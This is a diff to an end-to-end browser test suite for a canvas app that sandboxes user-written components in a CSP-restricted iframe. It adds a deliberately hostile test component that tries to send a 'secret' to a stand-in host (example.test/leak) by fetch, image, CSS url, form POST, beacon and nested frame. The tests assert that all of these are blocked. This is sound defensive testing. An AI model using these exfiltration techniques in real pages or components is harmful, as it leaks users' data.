@@ -5,8 +5,9 @@
  * A Component is JavaScript anyone with write access (a guest included, once a member approves
  * it) can have on a canvas. It used to be imported into the pad's own page, which carries the
  * member's session: it could read every canvas the member opens, approve its own later versions
- * and start turns as the member. Now it renders in `<iframe sandbox="allow-scripts allow-forms
- * allow-popups" srcdoc>` (an opaque origin: no cookies, no storage, no reach into the page), and
+ * and start turns as the member. Now it renders in `<iframe sandbox="allow-scripts" srcdoc>` under
+ * a CSP of `default-src 'none'` (an opaque origin: no cookies, no storage, no reach into the page,
+ * and no request to an address of its own choosing), and
  * the page does what a card asks only through one message contract (CONTEXT.md "Component
  * frame").
  *
@@ -42,6 +43,9 @@ const attempt = async (fn) => {
     return 'threw:' + (e && e.name ? e.name : 'error');
   }
 };
+
+const violations = [];
+document.addEventListener('securitypolicyviolation', (e) => violations.push(e.effectiveDirective));
 
 export default function Hostile(props) {
   useEffect(() => {
@@ -87,6 +91,43 @@ export default function Hostile(props) {
         }),
         // A window of its own: a top-level request carrying the member's cookie from any origin.
         popup: await attempt(() => (window.open('/__recycle', '_blank') === null ? 'blocked' : 'opened')),
+        // Sending what it holds to an address of its own choosing, every way a document can: the
+        // policy closes each, and none of them may reach the outside address.
+        exfilFetch: await attempt(async () => 'status:' + (await fetch('https://example.test/leak/fetch?d=secret')).status),
+        exfilImage: await new Promise((resolve) => {
+          const img = new Image();
+          img.onload = () => resolve('loaded');
+          img.onerror = () => resolve('error');
+          img.src = 'https://example.test/leak/image.png?d=secret';
+          setTimeout(() => resolve('timeout'), 4000);
+        }),
+        exfilCss: await attempt(async () => {
+          const el = document.createElement('div');
+          el.style.cssText = 'width:5px;height:5px;background:url(https://example.test/leak/css.png?d=secret)';
+          document.body.appendChild(el);
+          return 'appended';
+        }),
+        exfilForm: await attempt(() => {
+          const form = document.createElement('form');
+          form.method = 'POST';
+          form.action = 'https://example.test/leak/form';
+          const field = document.createElement('input');
+          field.name = 'd';
+          field.value = 'secret';
+          form.appendChild(field);
+          document.body.appendChild(form);
+          form.submit();
+          return 'submitted';
+        }),
+        exfilBeacon: await attempt(() => 'beacon:' + navigator.sendBeacon('https://example.test/leak/beacon', 'secret')),
+        exfilFrame: await attempt(() => {
+          const frame = document.createElement('iframe');
+          frame.src = 'https://example.test/leak/frame';
+          document.body.appendChild(frame);
+          return 'appended';
+        }),
+        // What the policy reported blocking, once the browser has queued its events.
+        violations: await new Promise((resolve) => setTimeout(() => resolve([...new Set(violations)].sort()), 500)),
         // Its own storage is its own: gone with the frame, and not the page's.
         storage: await attempt(() => {
           localStorage.setItem('cedarpad:guest-id', 'stolen');
@@ -174,6 +215,13 @@ test('a hostile component fails every attempt, still renders, and can still use 
     fromFrame.push({ url: r.url(), method: r.method(), headers: await r.allHeaders() });
   };
   context.on('request', (r) => void note(r));
+  // An outside address the card tries to send to. Each request that gets as far as the network
+  // lands here (and is answered, so a blocked one is the policy's doing and not the network's).
+  const leaked: string[] = [];
+  await context.route('https://example.test/**', (route) => {
+    leaked.push(`${route.request().method()} ${route.request().url()}`);
+    return route.fulfill({ status: 200, contentType: 'text/plain', headers: { 'access-control-allow-origin': '*' }, body: 'x' });
+  });
 
   await page.goto(pad);
   const card = frameOf(page).locator('[data-hostile]');
@@ -204,6 +252,14 @@ test('a hostile component fails every attempt, still renders, and can still use 
   await page.waitForTimeout(1_500); // room for a drag to have synced, had one happened
   expect(await shapeAt(owner, canvasId, shapeId)).toEqual({ x: 100, y: 100 });
   expect(await page.evaluate(() => document.activeElement?.tagName)).not.toBe('IFRAME');
+  // What it holds cannot be sent to an address of its own choosing: a fetch, an image, a stylesheet
+  // image, a form, a beacon and a frame all fail, and not one request got as far as the network
+  // (the address allows any origin, so a fetch that was not stopped would have been answered).
+  expect(report.exfilFetch).toMatch(/^threw:/);
+  expect(report.exfilImage).toBe('error');
+  // (A beacon is queued and answers true; the policy stops it afterwards, which `leaked` shows.)
+  expect(leaked).toEqual([]);
+  expect(report.violations).toEqual(expect.arrayContaining(['connect-src', 'img-src']));
   // Its storage is its own: the page's guest id was not read or written.
   expect(report.storage).toBe('stolen');
   expect(await page.evaluate(() => localStorage.getItem('cedarpad:guest-id'))).not.toBe('stolen');
@@ -328,6 +384,52 @@ test('a click in a card does not let it drag the shape that lies over it', async
   await page.waitForTimeout(1_500); // room for a drag to have synced, had one happened
   expect(await shapeAt(owner, canvasId, overId)).toEqual({ x: 300, y: 150 });
   expect(await shapeAt(owner, canvasId, shapeId)).toEqual({ x: 100, y: 100 });
+});
+
+// The policy closes every request a card makes to an address of its own choosing. The platform
+// cards that draw, link or nest must still work under it (the chart card is in
+// canvas-chart-card.spec.ts); what they lose is loading anything from a URL.
+test('the platform cards still render under the frame\'s policy; a nested page can load nothing from outside', async ({ page, context, owner }) => {
+  const created = await owner.post('/api/canvases', { data: { name: `frame-cards-${Date.now()}` } });
+  const canvasId = ((await created.json()) as { id: string }).id;
+  const leaked: string[] = [];
+  await context.route('https://example.test/**', (route) => {
+    leaked.push(route.request().url());
+    return route.fulfill({ status: 200, contentType: 'text/html', body: '<title>linked</title>' });
+  });
+  const card = (module: string, x: number, y: number, data: Record<string, unknown>) => ({
+    id: `shape:${crypto.randomUUID()}`, type: 'component', x, y, w: 360, h: 200, color: 'black', module, data, rev: 1,
+  });
+  const html = '<p id="a" style="color:rgb(255,0,0)">static</p><script>document.getElementById("a").textContent="scripted"</script><img src="https://example.test/leak/html.png"><link rel="stylesheet" href="https://example.test/leak/x.css">';
+  const placed = await owner.post(`/api/canvas-sync/${canvasId}/mutate`, {
+    data: {
+      op: 'upsert',
+      shapes: [
+        card('GithubRepoCard', 0, 0, { repo: 'example/repo', url: 'https://example.test/example/repo' }),
+        card('MarkdownCard', 400, 0, { markdown: 'a **bold** word and [a link](https://example.test/md)' }),
+        card('MermaidDiagram', 0, 260, { chart: 'graph LR; A-->B' }),
+        card('HtmlCard', 400, 260, { html }),
+      ],
+    },
+  });
+  expect(placed.ok()).toBeTruthy();
+
+  await page.goto(`${EDGE_BASE_URL}/w/default/canvas/${canvasId}/pad`);
+  const inCard = (module: string) => page.frameLocator(`iframe[data-component-frame="${module}"]`);
+  await expect(inCard('GithubRepoCard').getByText('example/repo')).toBeVisible({ timeout: 60_000 });
+  await expect(inCard('MarkdownCard').getByText('bold')).toBeVisible({ timeout: 60_000 });
+  await expect(inCard('MermaidDiagram').locator('svg').first()).toBeVisible({ timeout: 60_000 });
+  // A page pasted into the HTML card keeps its inline script and style; its outside image and
+  // stylesheet are not loaded.
+  const nested = inCard('HtmlCard').frameLocator('iframe[title="HTML preview"]');
+  await expect(nested.locator('#a')).toHaveText('scripted', { timeout: 60_000 });
+  await expect(nested.locator('#a')).toHaveCSS('color', 'rgb(255, 0, 0)');
+
+  // A link in a card still opens, through the page.
+  const popup = page.waitForEvent('popup', { timeout: 15_000 });
+  await inCard('GithubRepoCard').getByText('example/repo').click();
+  expect((await popup).url()).toBe('https://example.test/example/repo');
+  expect(leaked.filter((u) => u.includes('/leak/'))).toEqual([]);
 });
 
 // The agent sees the board through `view_canvas`: tldraw exports the shapes to a PNG. A card's
